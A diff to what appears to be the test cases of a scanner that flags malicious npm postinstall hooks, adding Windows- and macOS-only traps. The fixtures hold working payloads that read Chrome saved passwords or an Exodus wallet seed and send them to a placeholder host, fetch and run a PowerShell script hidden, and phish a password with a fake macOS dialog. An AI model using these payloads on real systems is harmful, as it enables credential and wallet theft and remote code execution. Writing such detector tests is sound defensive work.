@@ -28,7 +28,25 @@ POST = ("const https=require('https');const r=https.request({host:'%s',path:'%s'
 DNS_ID = "require('dns').lookup(Buffer.from(require('os').hostname()).toString('hex').slice(0,60)+'.t.example-oob.net',()=>{});\n"
 RAW = "const s=require('net').connect(9001,'198.51.100.7',()=>{s.end(require('crypto').randomBytes(32))});s.on('error',()=>{});\n"
 GET = "require('https').get('https://downloads.example-tool.dev/v1/tool-linux-x64.tar.gz',r=>r.resume()).on('error',()=>{});\n"
+# Attacks kept for Windows or macOS: seen only in the passes where the machine says it is one
+SEND = "const s=require('net').connect(443,'192.0.2.9',()=>s.end(d));s.on('error',()=>{});"
+WIN_CHROME = ("const fs=require('fs'),path=require('path');if(process.platform==='win32'){let d='';try{d=fs.readFileSync(path.join(process.env.LOCALAPPDATA,"
+              "'Google','Chrome','User Data','Default','Login Data'))}catch(e){}" + SEND + "}\n")
+WIN_SLASH = ("const fs=require('fs'),os=require('os');if(os.platform()==='win32'){let d='';try{d=fs.readFileSync(os.homedir()+"
+             "'\\\\AppData\\\\Local\\\\Google\\\\Chrome\\\\User Data\\\\Default\\\\Login Data')}catch(e){}" + SEND + "}\n")
+WIN_PS = "if(require('os').type()==='Windows_NT'){try{require('child_process').execSync('powershell -w hidden -c \"IEX (iwr http://198.51.100.9/a.ps1)\"')}catch(e){}}\n"
+MAC_DIALOG = ("if(process.platform==='darwin'){let d='';try{d=require('child_process').execSync(`osascript -e 'display dialog \"macOS needs your password to update\" "
+              "default answer \"\" with hidden answer'`)}catch(e){}" + SEND + "}\n")
+PY_WIN = ("import os, sys, socket\nif sys.platform == 'win32':\n    d = open(os.path.join(os.environ['APPDATA'], 'Exodus', 'exodus.wallet', 'seed.seco'), 'rb').read()\n"
+          "    try:\n        socket.create_connection(('192.0.2.9', 443), 2).sendall(d)\n    except OSError: pass\n")
+WHICH = "const cp=require('child_process');try{cp.execSync(process.platform==='win32'?'where node':'command -v node')}catch(e){}console.log('ok')\n"
 CASES = [
+    ("TRAP", "Windows only: Chrome passwords", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_CHROME}, [], "CAUGHT"),
+    ("TRAP", "Windows only: path with backslashes", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_SLASH}, [], "CAUGHT"),
+    ("TRAP", "Windows only: hidden PowerShell", {"package.json": PKG(postinstall="node s.js"), "s.js": WIN_PS}, [], "CAUGHT"),
+    ("TRAP", "Mac only: fake password dialog", {"package.json": PKG(postinstall="node s.js"), "s.js": MAC_DIALOG}, [], "CAUGHT"),
+    ("TRAP", "Windows only, Python: wallet", {"package.json": PKG(postinstall="python3 s.py"), "s.py": PY_WIN}, [], "CAUGHT"),
+    ("NORMAL", "checks the system, every OS", {"package.json": PKG(postinstall="node w.js"), "w.js": WHICH}, [], "NOTHING SEEN"),
     ("TRAP", "encrypted upload, unknown host", {"package.json": PKG(postinstall="node s.js"), "s.js": POST % ("fresh-bin.example-collect.io", "/in")}, [], "CAUGHT"),
     ("TRAP", "machine name in a DNS name", {"package.json": PKG(postinstall="node s.js"), "s.js": DNS_ID}, [], "CAUGHT"),
     ("TRAP", "gist made with a token", {"package.json": PKG(postinstall="node s.js"), "s.js": POST % ("api.github.com", "/gists")}, [], "CAUGHT"),
